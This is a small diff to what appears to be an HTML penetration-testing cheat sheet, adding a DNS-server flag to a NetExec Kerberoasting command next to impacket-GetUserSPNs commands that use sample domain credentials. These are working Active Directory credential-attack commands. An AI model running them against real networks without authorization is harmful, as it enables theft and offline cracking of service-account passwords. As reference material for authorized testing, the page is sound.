@@ -402,7 +402,7 @@ impacket-GetUserSPNs corp.local/jdoe:'Winter2025!' -dc-ip 10.0.0.10 -request -ou
 impacket-GetUserSPNs corp.local/jdoe:'Winter2025!' -dc-ip 10.0.0.10 -request-user svc_sql
 
 <span class="cm"># NetExec</span>
-nxc ldap 10.0.0.10 -u jdoe -p 'Winter2025!' --kerberoasting kerberoast_hashes.txt</code></pre></div>
+nxc ldap 10.0.0.10 -u jdoe -p 'Winter2025!' --kerberoasting kerberoast_hashes.txt --dns-server 10.0.0.10</code></pre></div>
           </div>
 
           <div class="cmd">
